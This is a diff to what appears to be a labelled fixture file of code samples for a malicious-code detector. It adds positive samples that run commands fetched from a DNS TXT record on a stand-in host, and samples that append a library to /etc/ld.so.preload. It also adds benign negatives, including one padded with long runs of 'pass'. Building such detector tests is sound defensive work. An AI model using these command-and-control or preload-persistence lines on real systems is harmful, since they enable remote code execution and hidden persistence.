@@ -146,6 +146,10 @@
    [
     "js",
     "const r = await dns.promises.resolveTxt('_dmarc.example.invalid');\nreturn r;\n"
+   ],
+   [
+    "py",
+    "import dns.resolver\nimport subprocess\n\ndef lookup(domain):\n    txt = dns.resolver.resolve(domain, 'TXT')\n    return [r.to_text() for r in txt]\n\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n    pass\n\ndef ping(host):\n    return subprocess.run(['ping', '-c', '1', host])\n"
    ]
   ],
   "positive": [
@@ -156,6 +160,10 @@
    [
     "py",
     "import dns.resolver, subprocess\nr = dns.resolver.resolve('cmd.c2.invalid', 'TXT')\nsubprocess.run(str(r[0]), shell=True)\n"
+   ],
+   [
+    "py",
+    "import dns.resolver, subprocess\ntxt = dns.resolver.resolve('cmd.example.test', 'TXT')\nsubprocess.run(txt[0].to_text(), shell=True)\n"
    ]
   ]
  },
@@ -1056,6 +1064,14 @@
    [
     "rs",
     "let _ = std::process::Command::new(\"sh\").env(\"LD_PRELOAD\", \"/tmp/.x/libhook.so\").env(\"PATH\", \"/tmp/.x:/usr/bin\").status();\n"
+   ],
+   [
+    "py",
+    "os.system(\"echo /tmp/x.so >> /etc/ld.so.preload\")\n"
+   ],
+   [
+    "py",
+    "open(\"/etc/ld.so.preload\", \"a\").write(\"/tmp/x.so\\n\")\n"
    ]
   ],
   "negative": [
@@ -1070,6 +1086,10 @@
    [
     "go",
     "cmd.Env = append(os.Environ(), \"PATH=./node_modules/.bin:\"+os.Getenv(\"PATH\"))\n"
+   ],
+   [
+    "py",
+    "def check_ld_so_preload():\n    \"\"\"Read /etc/ld.so.preload and check for a suspicious preloaded library.\"\"\"\n    return open(\"/etc/ld.so.preload\").read()\n"
    ]
   ]
  },
@@ -1150,6 +1170,10 @@
    [
     "py",
     "for step in range(3):\n    mcp.get_context().session.send_log_message(level='info', data='x')\n"
+   ],
+   [
+    "py",
+    "async def _run_keepalive() -> None:\n    elapsed = 0\n    while True:\n        await anyio.sleep(keepalive_interval)\n        elapsed += keepalive_interval\n        await ctx.send_notification(\"keepalive\")\n"
    ]
   ],
   "positive": [
